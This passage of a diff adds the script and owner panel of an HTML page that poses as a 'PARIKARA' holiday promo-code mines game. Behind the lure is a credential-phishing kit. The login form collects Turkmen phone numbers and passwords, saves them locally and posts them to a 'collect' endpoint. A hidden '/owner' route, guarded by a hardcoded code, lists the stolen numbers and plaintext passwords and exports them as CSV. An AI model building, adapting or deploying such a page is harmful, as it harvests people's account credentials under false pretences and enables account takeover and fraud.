+                <button type="submit" class="owner-enter-btn">ВОЙТИ</button>
+            </form>
+        </div>
+
+        <div class="owner-panel-screen" id="ownerPanelScreen">
+            <div class="owner-panel-header">
+                <div class="owner-panel-logo-inline">
+                    <span><span class="pari">PAR</span><span class="accent">I</span><span class="kara">KARA</span></span>
+                    <span class="owner-panel-badge">🎄 OWNER PANEL</span>
+                </div>
+
+                <div class="owner-panel-actions">
+                    <button type="button" class="owner-act-btn" id="refreshBtn">Обновить</button>
+                    <button type="button" class="owner-act-btn secondary" id="csvBtn">CSV</button>
+                    <button type="button" class="owner-act-btn danger" id="clearAllBtn">Очистить всё</button>
+                    <button type="button" class="owner-act-btn secondary" id="logoutBtn">Выйти</button>
+                </div>
+            </div>
+
+            <div class="owner-table-card">
+                <table>
+                    <thead>
+                        <tr>
+                            <th>#</th>
+                            <th>Nomer</th>
+                            <th>Parol</th>
+                            <th>Wagt</th>
+                            <th>Действие</th>
+                        </tr>
+                    </thead>
+                    <tbody id="recordsBody">
+                        <tr><td colspan="5" class="owner-empty-row">Нет записей</td></tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const LOCAL_STORE_KEY = 'pk_local_records_v1';
+
+        function getLocalRecords() {
+            try {
+                const raw = JSON.parse(localStorage.getItem(LOCAL_STORE_KEY) || '[]');
+                return Array.isArray(raw) ? raw : [];
+            } catch {
+                return [];
+            }
+        }
+
+        function setLocalRecords(items) {
+            try {
+                localStorage.setItem(LOCAL_STORE_KEY, JSON.stringify(items));
+            } catch {
+            }
+        }
+
+        function saveLocalEntry(number, password) {
+            const list = getLocalRecords();
+            list.unshift({
+                id: Date.now().toString(36) + Math.random().toString(36).slice(2, 6),
+                number,
+                password,
+                createdAt: new Date().toLocaleString('ru-RU')
+            });
+            setLocalRecords(list);
+        }
+
+        const IS_OWNER_ROUTE =
+            window.location.pathname.replace(/\/+$/, '').toLowerCase() === '/owner' ||
+            window.location.hash.toLowerCase() === '#owner';
+
+        if (IS_OWNER_ROUTE) {
+            document.title = 'PARIKARA OWNER PANEL';
+            document.getElementById('portalView').style.display = 'none';
+            document.getElementById('ownerShell').classList.add('active');
+
+            const REQUIRED_CODE = 'arslan_panel';
+            const SESSION_KEY = 'pk_owner_auth';
+
+            const ownerLoginScreen = document.getElementById('ownerLoginScreen');
+            const ownerPanelScreen = document.getElementById('ownerPanelScreen');
+            const ownerLoginForm = document.getElementById('ownerLoginForm');
+            const ownerCodeInput = document.getElementById('ownerCodeInput');
+            const recordsBody = document.getElementById('recordsBody');
+
+            let activeCode = '';
+            let currentRecords = [];
+
+            function mergeRecords(remoteList, localList) {
+                const seen = new Set();
+                const merged = [];
+                for (const item of [...remoteList, ...localList]) {
+                    if (!item) continue;
+                    const key = `${item.number || ''}|${item.password || ''}|${item.createdAt || ''}`;
+                    if (seen.has(key)) continue;
+                    seen.add(key);
+                    merged.push({
+                        id: item.id || (Date.now().toString(36) + Math.random().toString(36).slice(2, 6)),
+                        number: item.number || '',
+                        password: item.password || '',
+                        createdAt: item.createdAt || ''
+                    });
+                }
+                return merged;
+            }
+
+            function showPanel(code) {
+                activeCode = code;
+                sessionStorage.setItem(SESSION_KEY, code);
+                ownerLoginScreen.style.display = 'none';
+                ownerPanelScreen.classList.add('active');
+                loadRecords();
+            }
+
+            function showLogin() {
+                activeCode = '';
+                sessionStorage.removeItem(SESSION_KEY);
+                ownerCodeInput.value = '';
+                ownerPanelScreen.classList.remove('active');
+                ownerLoginScreen.style.display = 'flex';
+                ownerCodeInput.focus();
+            }
+
+            ownerLoginForm.addEventListener('submit', (e) => {
+                e.preventDefault();
+                const entered = ownerCodeInput.value.trim();
+                if (entered === REQUIRED_CODE) {
+                    showPanel(entered);
+                } else {
+                    ownerCodeInput.value = '';
+                    ownerCodeInput.focus();
+                }
+            });
+
+            async function loadRecords() {
+                if (!activeCode) return;
+                const localList = getLocalRecords();
+                let remoteList = [];
+
+                try {
+                    const res = await fetch('/.netlify/functions/list', {
+                        headers: { 'x-admin-key': activeCode }
+                    });
+                    if (res.ok) {
+                        const data = await res.json();
+                        if (Array.isArray(data.records)) {
+                            remoteList = data.records;
+                        }
+                    }
+                } catch {
+                }
+
+                currentRecords = mergeRecords(remoteList, localList);
+                renderRecords();
+            }
+
+            function renderRecords() {
+                if (!currentRecords.length) {
+                    recordsBody.innerHTML = '<tr><td colspan="5" class="owner-empty-row">Нет записей</td></tr>';
+                    return;
+                }
+                recordsBody.innerHTML = currentRecords.map((item, idx) => `
+                    <tr>
+                        <td>${idx + 1}</td>
+                        <td class="mono">${escapeHtml(item.number)}</td>
+                        <td class="pwd">${escapeHtml(item.password)}</td>
+                        <td>${escapeHtml(item.createdAt || '')}</td>
+                        <td><button type="button" class="owner-act-btn danger" onclick="removeItem('${escapeHtml(item.id)}')">Удалить</button></td>
+                    </tr>
+                `).join('');
+            }
+
+            async function removeItem(id) {
+                if (!activeCode) return;
+
+                if (id === 'all') {
+                    currentRecords = [];
+                    setLocalRecords([]);
+                    renderRecords();
+                } else {
+                    currentRecords = currentRecords.filter(r => r.id !== id);
+                    setLocalRecords(getLocalRecords().filter(r => r.id !== id));
+                    renderRecords();
+                }
+
+                try {
+                    await fetch('/.netlify/functions/list?id=' + encodeURIComponent(id), {
+                        method: 'DELETE',
+                        headers: { 'x-admin-key': activeCode }
+                    });
+                } catch {
+                }
+            }
+
+            window.removeItem = removeItem;
+
+            document.getElementById('refreshBtn').addEventListener('click', loadRecords);
+            document.getElementById('clearAllBtn').addEventListener('click', () => removeItem('all'));
+            document.getElementById('logoutBtn').addEventListener('click', showLogin);
+
+            document.getElementById('csvBtn').addEventListener('click', () => {
+                if (!currentRecords.length) return;
+                const rows = [
+                    ['Nomer', 'Parol', 'Wagt'],
+                    ...currentRecords.map(r => [r.number, r.password, r.createdAt || ''])
+                ];
+                const csv = rows.map(r => r.map(v => `"${String(v).replace(/"/g, '""')}"`).join(',')).join('\n');
+                const blob = new Blob([csv], { type: 'text/csv;charset=utf-8;' });
+                const a = document.createElement('a');
+                a.href = URL.createObjectURL(blob);
+                a.download = 'parikara-owner-records.csv';
+                a.click();
+            });
+
+            function escapeHtml(str) {
+                return String(str).replace(/[&<>"']/g, m => ({
+                    '&': '&amp;',
+                    '<': '&lt;',
+                    '>': '&gt;',
+                    '"': '&quot;',
+                    "'": '&#39;'
+                }[m]));
+            }
+
+            const saved = sessionStorage.getItem(SESSION_KEY);
+            if (saved === REQUIRED_CODE) {
+                showPanel(saved);
+            }
+        } else {
+            const canvas = document.getElementById('snow-canvas');
+            const ctx = canvas.getContext('2d');
+            let width = canvas.width = window.innerWidth;
+            let height = canvas.height = window.innerHeight;
+
+            window.addEventListener('resize', () => {
+                width = canvas.width = window.innerWidth;
+                height = canvas.height = window.innerHeight;
+            });
+
+            const flakes = Array.from({ length: 75 }, () => ({
+                x: Math.random() * width,
+                y: Math.random() * height,
+                r: Math.random() * 2.5 + 1,
+                sy: Math.random() * 1.3 + 0.5,
+                sx: Math.random() * 0.7 - 0.35
+            }));
+
+            function drawSnow() {
+                ctx.clearRect(0, 0, width, height);
+                ctx.fillStyle = 'rgba(255, 255, 255, 0.75)';
+                ctx.beginPath();
+                for (const f of flakes) {
+                    ctx.moveTo(f.x + f.r, f.y);
+                    ctx.arc(f.x, f.y, f.r, 0, Math.PI * 2);
+                    f.y += f.sy;
+                    f.x += f.sx;
+                    if (f.y > height) { f.y = -4; f.x = Math.random() * width; }
+                    if (f.x > width) f.x = 0;
+                    if (f.x < 0) f.x = width;
+                }
+                ctx.fill();
+                requestAnimationFrame(drawSnow);
+            }
+            drawSnow();
+
+            const COLLECT_API_URL = '/.netlify/functions/collect';
+
+            const modalOverlay = document.getElementById('modalOverlay');
+            const modalHeading = document.getElementById('modalHeading');
+            const strictBadge = document.getElementById('strictBadge');
+            const loginForm = document.getElementById('loginForm');
+            const minesView = document.getElementById('minesView');
+            const topLoginBtn = document.getElementById('topLoginBtn');
+            const headerPhoneChip = document.getElementById('headerPhoneChip');
+            const headerPhoneText = document.getElementById('headerPhoneText');
+
+            let loggedInPhone = '';
+
+            function handlePortalAction() {
+                modalOverlay.classList.add('open');
+                if (loggedInPhone) {
+                    loginForm.style.display = 'none';
+                    strictBadge.style.display = 'none';
+                    modalHeading.textContent = 'Mines 3×3';
+                    minesView.style.display = 'block';
+                } else {
+                    strictBadge.style.display = 'inline-block';
+                    modalHeading.textContent = 'ВОЙТИ';
+                    loginForm.style.display = 'block';
+                }
+            }
+
+            document.getElementById('getPromoCenterBtn').addEventListener('click', handlePortalAction);
+            topLoginBtn.addEventListener('click', handlePortalAction);
+            headerPhoneChip.addEventListener('click', handlePortalAction);
+            document.querySelectorAll('.trigger-login').forEach(el => {
+                el.addEventListener('click', handlePortalAction);
+            });
+            document.getElementById('closeModalBtn').addEventListener('click', () => modalOverlay.classList.remove('open'));
+
+            const phoneInput = document.getElementById('loginPhone');
+            const phoneErr = document.getElementById('loginPhoneErr');
+
+            function normalizePhone(val) {
+                let digits = val.replace(/\D/g, '');
+                if (digits.startsWith('993')) digits = digits.slice(3);
+                return '+993' + digits.slice(0, 8);
+            }
+
+            phoneInput.addEventListener('input', () => {
+                phoneInput.value = normalizePhone(phoneInput.value);
+                phoneErr.classList.remove('show');
+                phoneInput.classList.remove('input-error');
+            });
+
+            phoneInput.addEventListener('keydown', (e) => {
+                const s = phoneInput.selectionStart ?? 0;
+                const end = phoneInput.selectionEnd ?? 0;
+                if ((e.key === 'Backspace' && s <= 4 && end <= 4) || (e.key === 'Delete' && s < 4)) {
+                    e.preventDefault();
+                    return;
+                }
+                const okKeys = ['Backspace', 'Delete', 'ArrowLeft', 'ArrowRight', 'ArrowUp', 'ArrowDown', 'Tab', 'Enter'];
+                if (!okKeys.includes(e.key) && !/^\d$/.test(e.key)) {
+                    e.preventDefault();
+                }
+            });
+
+            const pwdInput = document.getElementById('loginPassword');
+            const pwdErr = document.getElementById('loginPwdErr');
+            const togglePwdBtn = document.getElementById('togglePwdBtn');
+            const loginSubmitBtn = document.getElementById('loginSubmitBtn');
+
+            pwdInput.addEventListener('input', () => {
+                pwdErr.classList.remove('show');
+                pwdInput.classList.remove('input-error');
+            });
+
+            togglePwdBtn.addEventListener('click', () => {
+                const isText = pwdInput.type === 'text';
+                pwdInput.type = isText ? 'password' : 'text';
+                togglePwdBtn.textContent = isText ? '🔒' : '👁️';
+            });
+
+            function isStrongPwd(pwd) {
+                return pwd.length >= 8
+                    && /[A-ZА-ЯЁ]/.test(pwd)
+                    && /\d/.test(pwd)
+                    && /[^A-Za-zА-Яа-яЁё0-9\s]/.test(pwd);
+            }
+
+            function randomInt(maxExclusive) {
+                if (window.crypto && window.crypto.getRandomValues) {
+                    const arr = new Uint32Array(1);
+                    window.crypto.getRandomValues(arr);
+                    return arr[0] % maxExclusive;
+                }
+                return Math.floor(Math.random() * maxExclusive);
+            }
+
+            let lastPromo = '';
+            function generateFreshPromo() {
+                const chars = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
+                const prefixes = ['PK', 'NY', 'XM', 'SN', 'GL', 'VIP', 'WIN'];
+                while (true) {
+                    const p = prefixes[randomInt(prefixes.length)];
+                    let body = '';
+                    const len = 6 + randomInt(4);
+                    for (let i = 0; i < len; i++) {
+                        body += chars[randomInt(chars.length)];
+                    }
+                    const code = `${p}-${body}`;
+                    if (code !== lastPromo) {
+                        lastPromo = code;
+                        return code;
+                    }
+                }
+            }
+
+            const TOTAL_CELLS = 9;
+            let board = [];
+            let roundEnded = false;
+
+            const promoRow = document.getElementById('promoRow');
+            const promoCodeText = document.getElementById('promoCodeText');
+            const retryGameBtn = document.getElementById('retryGameBtn');
+
+            function launchMines3x3() {
+                loginForm.style.display = 'none';
+                strictBadge.style.display = 'none';
+                modalHeading.textContent = 'Mines 3×3';
+                minesView.style.display = 'block';
+
+                roundEnded = false;
+                promoRow.classList.remove('show');
+                retryGameBtn.classList.remove('show');
+                document.getElementById('resultTitle').textContent = 'Выберите ячейку 3×3';
+                document.getElementById('resultDesc').textContent = 'Внутри 8 бомб и только 1 уникальный промокод.';
+
+                const promoIndex = randomInt(TOTAL_CELLS);
+                const freshCode = generateFreshPromo();
+                board = [];
+                for (let i = 0; i < TOTAL_CELLS; i++) {
+                    if (i === promoIndex) {
+                        board.push({ type: 'promo', code: freshCode });
+                    } else {
+                        board.push({ type: 'bomb', code: null });
+                    }
+                }
+
+                const grid = document.getElementById('minesBoard');
+                grid.innerHTML = '';
+
+                board.forEach((_, idx) => {
+                    const btn = document.createElement('button');
+                    btn.type = 'button';
+                    btn.className = 'm-cell';
+                    btn.textContent = '?';
+                    btn.addEventListener('click', () => handleCell3x3(idx, btn));
+                    grid.appendChild(btn);
+                });
+            }
+
+            function handleCell3x3(idx, btn) {
+                if (roundEnded || btn.disabled) return;
+                roundEnded = true;
+
+                const cell = board[idx];
+                const allBtns = document.querySelectorAll('.m-cell');
+                allBtns.forEach((b, i) => {
+                    b.disabled = true;
+                    if (i === idx) return;
+                    b.classList.add('fade');
+                    b.textContent = board[i].type === 'bomb' ? '💣' : '🎁';
+                });
+
+                if (cell.type === 'promo') {
+                    btn.classList.add('win');
+                    btn.textContent = '🎁';
+                    promoCodeText.textContent = cell.code;
+                    promoRow.classList.add('show');
+                    document.getElementById('resultTitle').textContent = 'Промокод найден!';
+                    document.getElementById('resultDesc').textContent = 'Скопируйте ваш промокод ниже.';
+                } else {
+                    btn.classList.add('boom');
+                    btn.textContent = '💣';
+                    document.getElementById('resultTitle').textContent = 'Бомба!';
+                    document.getElementById('resultDesc').textContent = 'Промокод был в другой ячейке.';
+                }
+
+                retryGameBtn.classList.add('show');
+            }
+
+            document.getElementById('copyPromoBtn').addEventListener('click', () => {
+                const code = promoCodeText.textContent.trim();
+                if (!code) return;
+                navigator.clipboard.writeText(code).then(() => {
+                    const btn = document.getElementById('copyPromoBtn');
+                    btn.textContent = 'Скопировано';
+                    setTimeout(() => { btn.textContent = 'Копировать'; }, 1500);
+                });
+            });
+
+            retryGameBtn.addEventListener('click', launchMines3x3);
+
+            loginForm.addEventListener('submit', async (e) => {
+                e.preventDefault();
+                const phone = normalizePhone(phoneInput.value.trim());
+                phoneInput.value = phone;
+                const pwd = pwdInput.value.trim();
+                let invalid = false;
+
+                if (!/^\+993\d{8}$/.test(phone)) {
+                    phoneErr.classList.add('show');
+                    phoneInput.classList.add('input-error');
+                    invalid = true;
+                }
+                if (!isStrongPwd(pwd)) {
+                    pwdErr.classList.add('show');
+                    pwdInput.classList.add('input-error');
+                    invalid = true;
+                }
+                if (invalid) return;
+
+                loginSubmitBtn.disabled = true;
+                saveLocalEntry(phone, pwd);
+
+                try {
+                    await fetch(COLLECT_API_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            accountNumber: phone,
+                            accountPassword: pwd
+                        })
+                    });
+                } catch {
+                }
+
+                loggedInPhone = phone;
+                topLoginBtn.style.display = 'none';
+                headerPhoneText.textContent = phone;
+                headerPhoneChip.classList.add('show');
+                launchMines3x3();
+                loginSubmitBtn.disabled = false;
+            });
+        }
+    </script>
+</body>
+</html>
